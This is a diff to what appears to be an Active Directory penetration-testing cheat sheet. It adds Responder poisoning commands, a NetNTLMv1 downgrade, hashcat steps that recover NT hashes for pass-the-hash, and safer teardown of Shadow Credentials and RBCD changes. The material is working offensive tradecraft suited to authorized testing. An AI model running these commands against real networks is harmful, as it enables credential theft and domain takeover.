@@ -30,8 +30,8 @@ certipy find -u user@corp.local -p pass -dc-ip DC_IP -vulnerable -stdout
 # Poison LLMNR(5355)/NBT-NS(137)/mDNS(5353) + rogue WPAD + rogue auth servers (CAPTURE mode)
 sudo responder -I eth0 -wd
 #   -w  rogue WPAD proxy (harvests proxy auth)      -d  answer DHCP (noisier)
-# Force NetNTLMv1 (downgrade) where the client allows it -> crackable to NTLM via rainbow tables
-#   edit Responder.conf: Challenge = 1122334455667788  (static challenge for crack.sh/rainbow)
+# Force NetNTLMv1 (downgrade) where the client allows it -> recoverable to the NT hash
+#   edit Responder.conf: Challenge = 1122334455667788  (static challenge: needed for the Mandiant rainbow tables)
 sudo responder -I eth0 -wd --lm --disable-ess          # request LM + disable Extended Session Security
 # Basic-auth WPAD prompt (coax cleartext where NTLM is hardened) — gate; user-visible
 #   Responder.conf: Force_WPAD_Auth = On ; Basic = On
@@ -44,7 +44,14 @@ Crack captures:
 ```bash
 hashcat -m 5600 netntlmv2.txt wordlist.txt -r rules/best64.rule   # NetNTLMv2 (dict/rule only)
 hashcat -m 5500 netntlmv1.txt wordlist.txt                        # NetNTLMv1
-# NetNTLMv1 with static challenge 1122334455667788 -> crack.sh yields the NTLM hash directly (PtH)
+# NetNTLMv1 -> NT hash regardless of password strength (crack.sh, the old hosted service, is offline):
+#   (a) no ESS + challenge 1122334455667788: look up each DES half in Mandiant's free Net-NTLMv1
+#       rainbow tables (gs://net-ntlmv1-tables, released 2026-01-15), then rebuild the NT hash
+#   (b) any challenge: full DES search on GPUs
+ntlmv1-multi --ntlmv1 '<Responder NTLMv1 line>' --hashcat                 # CT1/CT2 lines for -m 14000 + CT3
+hashcat -m 14000 -a 3 -1 charsets/DES_full.charset --hex-charset des.txt ?1?1?1?1?1?1?1?1
+#   deskey_to_ntlm.pl / ct3_to_ntlm.bin (hashcat-utils) -> full NT hash; confirm with:
+hashcat -m 27000 netntlmv1.txt nt-candidates.txt                           # NetNTLMv1 / NetNTLMv1+ESS (NT)
 john --format=netntlmv2 --wordlist=rockyou.txt netntlmv2.txt
 ```
 
@@ -161,8 +168,11 @@ This is authenticated→SYSTEM on any host **not enforcing SMB signing**. Prove 
 ```bash
 # RBCD: clear the attribute you wrote
 bloodyAD -u user -p pass -d corp.local --host DC_IP remove rbcd TARGET$ ATTACKER$
-# Shadow Credentials: remove the key you added
-certipy shadow clear -u user@corp.local -p pass -account 'victim$' -dc-ip DC_IP
+# Shadow Credentials: remove ONLY the key you added (by its DeviceID, printed when it was added
+#   or shown by `certipy shadow list`). `shadow clear` wipes every msDS-KeyCredentialLink value,
+#   including legitimate Windows Hello for Business / device keys -- never use it in teardown.
+certipy shadow remove -u user@corp.local -p pass -account 'victim$' -device-id <DEVICE_ID> -dc-ip DC_IP
+#   or: pywhisker -d corp.local -u user -p pass --target 'victim$' --action remove --device-id <DEVICE_ID>
 # Computer accounts you created (--add-computer): delete them
 # DCSync rights you granted (--escalate-user): remove the ACE
 # ESC8/ESC11 certs: revoke at the CA (krbtgt rotation does NOT revoke certs)
